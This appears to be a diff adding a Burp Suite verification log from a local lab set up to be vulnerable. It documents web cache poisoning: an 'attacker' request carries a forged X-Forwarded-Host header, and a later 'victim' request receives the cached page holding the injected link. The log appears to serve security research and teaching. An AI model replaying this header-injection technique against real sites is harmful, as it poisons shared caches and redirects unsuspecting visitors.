@@ -1,0 +1,29 @@
+Burp Suite Community Edition v2026.7.2 - verification log (vulnerable environment)
+Burp proxy listener: 127.0.0.1:8080 (Intercept off), target http://127.0.0.1:8088
+
+1) Attacker request sent through Burp proxy (captured in Proxy > HTTP history, sent to Repeater):
+   GET / HTTP/1.1
+   Host: 127.0.0.1:8088
+   User-Agent: burp-attacker
+   Accept: */*
+   X-Forwarded-Host: campus-notices.example
+   Connection: keep-alive
+
+   Observed response: HTTP/1.1 200 OK, X-Cache-Status: MISS (cold cache) then HIT on repeat,
+   X-Lab-Mode: vulnerable, permanent link in HTML: http://campus-notices.example/
+   (screenshot docs/screenshots/27_burpsuite_repeater_poisoned_link.png)
+
+2) Independent visitor request sent through Burp proxy (no X-Forwarded-Host):
+   GET / HTTP/1.1
+   Host: 127.0.0.1:8088
+   User-Agent: burp-victim
+   Accept: */*
+   Connection: keep-alive
+
+   Observed response: HTTP/1.1 200 OK, X-Cache-Status: HIT,
+   X-Rendered-At: 2026-12-15 21:49:44 UTC, Cache-Control: public, max-age=300,
+   X-Lab-Mode: vulnerable
+   (screenshot docs/screenshots/28_burpsuite_http_history_hit.png)
+
+Scenario B in Burp Repeater is documented as a manual procedure in
+docs/research/BURP_VERIFICATION.md (section 3).
